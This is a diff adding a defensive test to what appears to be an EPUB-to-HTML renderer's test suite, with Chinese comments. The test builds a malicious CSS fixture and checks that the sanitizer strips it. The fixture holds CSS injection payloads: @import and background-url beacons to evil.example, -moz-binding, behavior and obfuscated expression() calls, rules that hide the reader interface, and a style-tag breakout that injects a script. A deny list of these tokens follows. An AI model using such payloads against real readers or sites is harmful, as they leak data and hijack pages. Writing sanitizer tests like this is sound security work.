@@ -298,6 +298,46 @@ with tempfile.TemporaryDirectory() as td:
 check("EXP-02", "#123456" in _doc and "font-weight:700" in _doc,
       "CSS 样式表与内联 style 均保留")
 
+# EXP-02/SEC：书内 CSS 的白名单清洗。EXP-01 曾因 SVG <style> 可外发信息、
+# 隐藏外壳 UI 而拦截；放行正文 CSS 后同类攻击面必须继续封住。
+_evil_css = (
+    "@import url(https://evil.example/x.css);\n"
+    "body{background:url(https://evil.example/beacon?t=1)}\n"
+    "#reader{display:none}\n#meta .t{visibility:hidden}\n"
+    "p{-moz-binding:url(https://evil/b.xml);behavior:url(b.htc);"
+    "width:expression(alert(1));color:blue}\n"
+    r"p{w\69 dth:expr\65 ssion(alert(1))}" "\n"
+    "p{exp/**/ression:1;color:red}\n"
+    "@media(max-width:600px){p{color:#123456!important}}\n"
+    "@font-face{font-family:x;src:url(data:font/woff2;base64,AAAA)}\n"
+    "p{font-weight:700}\n"
+    'p::after{content:"</style><script>alert(1)</script>"}'
+)
+_evil_book = make_epub({
+    "OEBPS/content.opf": _css_opf,
+    "OEBPS/nav.xhtml": NAV,
+    "OEBPS/book.css": _evil_css,
+    "OEBPS/c1.xhtml": (
+        f'<html {XHTML}><head><style>body{{display:none}}</style></head>'
+        f'<body><p>正文</p></body></html>'
+    ),
+    "OEBPS/c2.xhtml": f'<html {XHTML}><body><p>二</p></body></html>',
+})
+with tempfile.TemporaryDirectory() as td:
+    _out = Path(td) / "out.html"
+    R.render(_evil_book, _out)
+    _doc = _out.read_text(encoding="utf-8")
+_body_start = _doc.find("书籍自带样式表")
+_book_part = _doc[_body_start:] if _body_start >= 0 else ""
+for _bad in ("@import", "evil.example", "-moz-binding", "behavior:",
+             "expression(", "expr\\65", "#reader{", "#meta .t",
+             "body{display:none}"):
+    check("SEC-CSS", _bad not in _book_part, f"危险 CSS 不得进入导出物: {_bad}")
+for _good in ("#123456", "font-weight:700", "@media", "@font-face"):
+    check("SEC-CSS", _good in _book_part, f"合法排版 CSS 必须保留: {_good}")
+check("SEC-CSS", "\\3c " in _doc and "</style><script>" not in _doc,
+      "尖括号必须转义，CSS 不能闭合 style 标签")
+
 
 if __name__ == "__main__":
     ok = 0
